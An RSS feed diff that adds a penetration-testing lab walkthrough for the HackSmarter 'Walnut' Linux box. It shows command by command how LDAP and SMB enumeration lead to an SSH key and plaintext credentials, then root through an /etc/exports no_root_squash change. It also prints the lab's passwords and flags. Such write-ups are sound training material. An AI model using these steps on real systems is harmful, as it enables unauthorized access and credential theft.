@@ -6,8 +6,277 @@
     <description>Recent content in HackSmarter Walkthroughs  on Null Blog</description>
     <generator>Hugo</generator>
     <language>en</language>
-    <lastBuildDate>Thu, 10 Dec 2026 00:00:00 +0000</lastBuildDate>
+    <lastBuildDate>Sat, 12 Dec 2026 00:00:00 +0000</lastBuildDate>
     <atom:link href="https://nvru.github.io/walkthrough/hsm/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>Walnut - Walkthrough</title>
+      <link>https://nvru.github.io/walkthrough/hsm/walnut/</link>
+      <pubDate>Sat, 12 Dec 2026 00:00:00 +0000</pubDate>
+      <guid>https://nvru.github.io/walkthrough/hsm/walnut/</guid>
+      <description>Walkthrough for the Walnut lab (Medium Linux).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Linux (Ubuntu)</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.89.39</code></li>
+<li><strong>Target IP:</strong> <code>10.1.114.35</code></li>
+<li><strong>Hostname:</strong> <code>walnut.local</code></li>
+<li><strong>Initial Credentials:</strong> <code>larryburns:IloveMontgommery!</code></li>
+</ul>
+<p>You have been assigned a penetration test on a critical Linux server in the client&rsquo;s environment. The objective is to gain root-level access and demonstrate maximum impact.</p>
+<p>The client provided credentials for an <strong>Assumed Breach</strong> scenario.</p>
+<blockquote>
+<p>The credentials are not wrong. The box is working as intended&hellip; Try Harder ;)</p>
+</blockquote>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.114.35 -b <span style="color:#ae81ff">500</span> -- -Pn -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE     VERSION
+</span></span><span style="display:flex;"><span>22/tcp    open  ssh         OpenSSH 9.6p1 Ubuntu 3ubuntu13.18 (Ubuntu Linux; protocol 2.0)
+</span></span><span style="display:flex;"><span>111/tcp   open  rpcbind     2-4 (RPC #100000)
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn Samba smbd 4
+</span></span><span style="display:flex;"><span>389/tcp   open  ldap        OpenLDAP 2.2.X - 2.3.X
+</span></span><span style="display:flex;"><span>445/tcp   open  netbios-ssn Samba smbd 4
+</span></span><span style="display:flex;"><span>2049/tcp  open  nfs_acl     3 (RPC #100227)
+</span></span><span style="display:flex;"><span>39329/tcp open  mountd      1-3 (RPC #100005)
+</span></span><span style="display:flex;"><span>46117/tcp open  nlockmgr    1-4 (RPC #100021)
+</span></span><span style="display:flex;"><span>52695/tcp open  mountd      1-3 (RPC #100005)
+</span></span><span style="display:flex;"><span>53077/tcp open  mountd      1-3 (RPC #100005)
+</span></span><span style="display:flex;"><span>57691/tcp open  status      1 (RPC #100024)
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p>The scan exposed a Linux host running SMB, LDAP, and NFS:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Notes</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1 Ubuntu</td>
+			</tr>
+			<tr>
+					<td>111</td>
+					<td>rpcbind</td>
+					<td>RPC port mapper</td>
+			</tr>
+			<tr>
+					<td>139/445</td>
+					<td>SMB</td>
+					<td>Samba smbd 4</td>
+			</tr>
+			<tr>
+					<td>389</td>
+					<td>LDAP</td>
+					<td>OpenLDAP</td>
+			</tr>
+			<tr>
+					<td>2049</td>
+					<td>NFS</td>
+					<td>Network File System</td>
+			</tr>
+			<tr>
+					<td>39329/52695/53077</td>
+					<td>mountd</td>
+					<td>NFS mount daemon</td>
+			</tr>
+			<tr>
+					<td>46117</td>
+					<td>nlockmgr</td>
+					<td>NFS lock manager</td>
+			</tr>
+	</tbody>
+</table>
+<h3 id="hosts-entry">Hosts Entry</h3>
+<p>I generated a hosts entry with NetExec.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.114.35 --generate-hosts-file /etc/hosts
+</span></span></code></pre></div><p><img alt="Generate hosts file" loading="lazy" src="/images/hsm/walnut/02.png"></p>
+<p>NetExec added the entry in uppercase, so I also made sure the lowercase hostname resolved.</p>
+<h3 id="ssh">SSH</h3>
+<p>I first tried SSH with the provided credentials, but password authentication did not work for <code>larryburns</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh 10.1.114.35 -l larryburns
+</span></span></code></pre></div><p><img alt="SSH as larryburns failed" loading="lazy" src="/images/hsm/walnut/01.png"></p>
+<h3 id="smb">SMB</h3>
+<p>I validated the credentials against SMB.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.114.35 -u <span style="color:#e6db74">&#39;larryburns&#39;</span> -p <span style="color:#e6db74">&#39;IloveMontgommery!&#39;</span> --shares
+</span></span></code></pre></div><p>The credentials were valid, but no shares were available. NetExec treated <code>larryburns</code> as a guest account, so the resulting guest permissions were not useful.</p>
+<p><img alt="SMB shares as larryburns" loading="lazy" src="/images/hsm/walnut/04.png"></p>
+<p>I repeated the check using the hostname.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb walnut.local -u larryburns -p <span style="color:#e6db74">&#39;IloveMontgommery!&#39;</span> --shares
+</span></span></code></pre></div><p>The result was the same.</p>
+<p><img alt="SMB shares via hostname" loading="lazy" src="/images/hsm/walnut/05.png"></p>
+<h3 id="nfs">NFS</h3>
+<p>I enumerated NFS exports.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc nfs walnut.local --enum-shares
+</span></span></code></pre></div><p>NFS enumeration also returned nothing useful.</p>
+<p><img alt="NFS shares" loading="lazy" src="/images/hsm/walnut/03.png"></p>
+<h3 id="ldap">LDAP</h3>
+<p>I checked LDAP authentication.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc ldap walnut.local -u larryburns -p <span style="color:#e6db74">&#39;IloveMontgommery!&#39;</span>
+</span></span></code></pre></div><p><img alt="LDAP authentication" loading="lazy" src="/images/hsm/walnut/06.png"></p>
+<p>This was OpenLDAP rather than Active Directory, so I queried it directly.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ldapsearch -x -H ldap://walnut.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -D <span style="color:#e6db74">&#34;uid=larryburns,ou=people,dc=walnut,dc=local&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -w <span style="color:#e6db74">&#39;IloveMontgommery!&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -b <span style="color:#e6db74">&#34;dc=walnut,dc=local&#34;</span>
+</span></span></code></pre></div><p>The output exposed credentials for the <code>automation</code> user.</p>
+<p><img alt="LDAP search results" loading="lazy" src="/images/hsm/walnut/07.png"></p>
+<hr>
+<h2 id="foothold-as-automation">Foothold as automation</h2>
+<p>I validated the discovered credentials over SMB.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb walnut.local -u automation -p <span style="color:#e6db74">&#39;asdh023incasdahff9&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="automation SMB access" loading="lazy" src="/images/hsm/walnut/08.png"></p>
+<p>SSH with the password did not work because the account required a public key.</p>
+<p><img alt="automation SSH requires key" loading="lazy" src="/images/hsm/walnut/09.png"></p>
+<h3 id="automation-share">Automation Share</h3>
+<p>The <code>automation</code> account had access to the <code>automation</code> share.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#e6db74">&#34;//walnut.local/automation&#34;</span> -U <span style="color:#e6db74">&#39;automation%asdh023incasdahff9&#39;</span>
+</span></span></code></pre></div><p><img alt="automation share" loading="lazy" src="/images/hsm/walnut/10.png"></p>
+<p><img alt="automation share contents" loading="lazy" src="/images/hsm/walnut/11.png"></p>
+<p>The share contained a home directory layout.</p>
+<p><img alt="automation home files" loading="lazy" src="/images/hsm/walnut/12.png"></p>
+<p>Inside <code>.ssh</code> was a private key.</p>
+<p><img alt="automation private key" loading="lazy" src="/images/hsm/walnut/13.png"></p>
+<h3 id="ssh-as-automation">SSH as automation</h3>
+<p>I downloaded the key and used it to authenticate.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh 10.1.114.35 -l automation -i id_rsa
+</span></span></code></pre></div><p><img alt="SSH as automation" loading="lazy" src="/images/hsm/walnut/14.png"></p>
+<p>I checked sudo permissions, but <code>automation</code> had none.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions for automation" loading="lazy" src="/images/hsm/walnut/15.png"></p>
+<p>There was also no <code>doas</code> access.</p>
+<p><img alt="doas check" loading="lazy" src="/images/hsm/walnut/16.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="local-job-accounts">Local Job Accounts</h3>
+<p>Inside <code>automation</code>&rsquo;s home directory was a <code>.hidden</code> directory containing four files.</p>
+<p><img alt=".hidden directory" loading="lazy" src="/images/hsm/walnut/17.png"></p>
+<p>The files looked like they could contain credentials.</p>
+<p><img alt=".hidden file contents" loading="lazy" src="/images/hsm/walnut/18.png"></p>
+<p>I checked <code>/etc/passwd</code> and found four additional users: <code>localjob1</code> through <code>localjob4</code>.</p>
+<p><img alt="localjob users" loading="lazy" src="/images/hsm/walnut/19.png"></p>
+<p>Before checking the individual accounts, I reviewed the scripts and logs in the home directory.</p>
+<p><img alt="Automation scripts" loading="lazy" src="/images/hsm/walnut/20.png"></p>
+<p><img alt="Automation logs" loading="lazy" src="/images/hsm/walnut/21.png"></p>
+<p>The <code>.hidden</code> filenames matched MD5 hashes of the usernames.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#f92672">{</span>1..4<span style="color:#f92672">}</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>  h<span style="color:#f92672">=</span><span style="color:#66d9ef">$(</span>echo -n <span style="color:#e6db74">&#34;localjob</span>$i<span style="color:#e6db74">&#34;</span> | md5sum | cut -d<span style="color:#e6db74">&#39; &#39;</span> -f1<span style="color:#66d9ef">)</span>
+</span></span><span style="display:flex;"><span>  echo <span style="color:#e6db74">&#34;====================&#34;</span>
+</span></span><span style="display:flex;"><span>  echo <span style="color:#e6db74">&#34;User: localjob</span>$i<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>  echo <span style="color:#e6db74">&#34;Hash: </span>$h<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">for</span> f in .hidden/<span style="color:#e6db74">&#34;</span>$h<span style="color:#e6db74">&#34;</span>*; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">[</span> -f <span style="color:#e6db74">&#34;</span>$f<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">]</span> <span style="color:#f92672">&amp;&amp;</span> <span style="color:#f92672">{</span>
+</span></span><span style="display:flex;"><span>      echo <span style="color:#e6db74">&#34;Found file: </span>$f<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>      echo <span style="color:#e6db74">&#34;Content:&#34;</span>
+</span></span><span style="display:flex;"><span>      cat <span style="color:#e6db74">&#34;</span>$f<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">}</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>
+</span></span></code></pre></div><p><img alt="Extracted localjob credentials" loading="lazy" src="/images/hsm/walnut/22.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>localjob1:brYfZknjTirtrPgM8V65
+</span></span><span style="display:flex;"><span>localjob2:cKvFZVPbrxEqCkCLPM70
+</span></span><span style="display:flex;"><span>localjob3:vyZzRcreRGDjbq9t19Tb
+</span></span><span style="display:flex;"><span>localjob4:Q8NPUgCvuBQ636tzFBh3
+</span></span></code></pre></div><h3 id="localjob1--localjob2">localjob1 / localjob2</h3>
+<p><code>localjob1</code> had no sudo permissions.</p>
+<p><img alt="localjob1 sudo check" loading="lazy" src="/images/hsm/walnut/23.png"></p>
+<p>There was nothing useful in the account.</p>
+<p><img alt="localjob1 enumeration" loading="lazy" src="/images/hsm/walnut/24.png"></p>
+<p><code>localjob2</code> was also a dead end.</p>
+<p><img alt="localjob2 enumeration" loading="lazy" src="/images/hsm/walnut/25.png"></p>
+<p><img alt="localjob2 checks" loading="lazy" src="/images/hsm/walnut/26.png"></p>
+<h3 id="localjob3">localjob3</h3>
+<p><code>localjob3</code> had an empty bash history.</p>
+<p><img alt="localjob3 history" loading="lazy" src="/images/hsm/walnut/27.png"></p>
+<p>However, <code>localjob3</code> could restart the NFS service without a password.</p>
+<p><img alt="localjob3 sudo permissions" loading="lazy" src="/images/hsm/walnut/28.png"></p>
+<p><code>/etc/exports</code> also had extended permissions.</p>
+<p><img alt="exports permissions" loading="lazy" src="/images/hsm/walnut/29.png"></p>
+<p>I checked the ACLs.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getfacl /etc/exports
+</span></span></code></pre></div><p><img alt="getfacl exports" loading="lazy" src="/images/hsm/walnut/30.png"></p>
+<p><code>localjob3</code> could read and write the file. I added <code>/root</code> as an NFS export with <code>rw</code>, <code>sync</code>, and <code>no_root_squash</code>.</p>
+<p><img alt="Edit exports" loading="lazy" src="/images/hsm/walnut/31.png"></p>
+<p>I restarted NFS and re-enumerated the shares.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/bin/systemctl restart nfs-kernel-server.service
+</span></span><span style="display:flex;"><span>nxc nfs walnut.local --enum-shares
+</span></span></code></pre></div><p><img alt="NFS exports after change" loading="lazy" src="/images/hsm/walnut/32.png"></p>
+<p><img alt="Root NFS export" loading="lazy" src="/images/hsm/walnut/33.png"></p>
+<p><img alt="Root NFS export confirmation" loading="lazy" src="/images/hsm/walnut/34.png"></p>
+<h3 id="root-via-nfs">Root via NFS</h3>
+<p>I generated a new SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh-keygen -q -N <span style="color:#e6db74">&#39;&#39;</span> -f walnut
+</span></span></code></pre></div><p><img alt="Generate root SSH key" loading="lazy" src="/images/hsm/walnut/35.png"></p>
+<p>Using NetExec, I uploaded the public key directly to root&rsquo;s <code>authorized_keys</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc nfs walnut.local --put-file walnut.pub /root/.ssh/authorized_keys
+</span></span></code></pre></div><p>Alternatively, I could mount the exported <code>/root</code> directory and write the key manually.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mkdir -p /tmp/walnut-root
+</span></span><span style="display:flex;"><span>sudo mount -t nfs walnut.local:/root /tmp/walnut-root
+</span></span><span style="display:flex;"><span>sudo mkdir -p /tmp/walnut-root/.ssh
+</span></span><span style="display:flex;"><span>sudo cp walnut.pub /tmp/walnut-root/.ssh/authorized_keys
+</span></span><span style="display:flex;"><span>sudo chmod <span style="color:#ae81ff">700</span> /tmp/walnut-root/.ssh
+</span></span><span style="display:flex;"><span>sudo chmod <span style="color:#ae81ff">600</span> /tmp/walnut-root/.ssh/authorized_keys
+</span></span></code></pre></div><p>Either method allowed me to authenticate as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh root@walnut.local -i walnut
+</span></span></code></pre></div><p><img alt="Root access via NFS" loading="lazy" src="/images/hsm/walnut/36.png"></p>
+<p><code>localjob4</code> had no sudo permissions or useful group memberships.</p>
+<p><img alt="localjob4 sudo check" loading="lazy" src="/images/hsm/walnut/37.png"></p>
+<p><img alt="localjob4 groups" loading="lazy" src="/images/hsm/walnut/38.png"></p>
+<h3 id="cleanup">Cleanup</h3>
+<p>I removed the <code>/root</code> export from <code>/etc/exports</code>.</p>
+<p><img alt="Remove root export" loading="lazy" src="/images/hsm/walnut/39.png"></p>
+<p>Then I restarted NFS again.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/bin/systemctl restart nfs-kernel-server.service
+</span></span></code></pre></div><p><img alt="Restart NFS" loading="lazy" src="/images/hsm/walnut/40.png"></p>
+<hr>
+<h2 id="tools">Tools</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cargo install rustscan
+</span></span><span style="display:flex;"><span>pipx install netexec
+</span></span></code></pre></div><table>
+	<thead>
+			<tr>
+					<th>Tool</th>
+					<th>Install / Reference</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>smbclient</code></td>
+					<td>System package (Samba); <code>man smbclient</code></td>
+			</tr>
+			<tr>
+					<td><code>ldapsearch</code></td>
+					<td>System package (OpenLDAP); <code>man ldapsearch</code></td>
+			</tr>
+			<tr>
+					<td><code>nfs-common</code></td>
+					<td>System package; <code>man mount.nfs</code></td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>larryburns:IloveMontgommery!     # initial SMB / LDAP
+</span></span><span style="display:flex;"><span>automation:asdh023incasdahff9    # LDAP / SMB
+</span></span><span style="display:flex;"><span>localjob1:brYfZknjTirtrPgM8V65
+</span></span><span style="display:flex;"><span>localjob2:cKvFZVPbrxEqCkCLPM70
+</span></span><span style="display:flex;"><span>localjob3:vyZzRcreRGDjbq9t19Tb
+</span></span><span style="display:flex;"><span>localjob4:Q8NPUgCvuBQ636tzFBh3
+</span></span><span style="display:flex;"><span>root:SSH key (walnut)            # written through NFS no_root_squash
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:c3dcdda3950b1eca68477ce65da82392
+</span></span><span style="display:flex;"><span>root:f42a447b64f431b99d7fe59f65f71bc7
+</span></span></code></pre></div><hr>
+<h2 id="summary">Summary</h2>
+<p>The initial credentials worked over SMB and LDAP but did not provide SSH access. LDAP enumeration exposed the <code>automation</code> account, whose SMB home directory contained an SSH private key. After authenticating as <code>automation</code>, a hidden directory revealed credentials for four <code>localjob</code> users. <code>localjob3</code> could restart NFS and had write access to <code>/etc/exports</code>, so I added <code>/root</code> as an export with <code>no_root_squash</code>, restarted NFS, and wrote an SSH key into root&rsquo;s <code>authorized_keys</code>. That provided root access and completed the challenge.</p>
+]]></content:encoded>
+    </item>
     <item>
       <title>Queued - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/queued/</link>
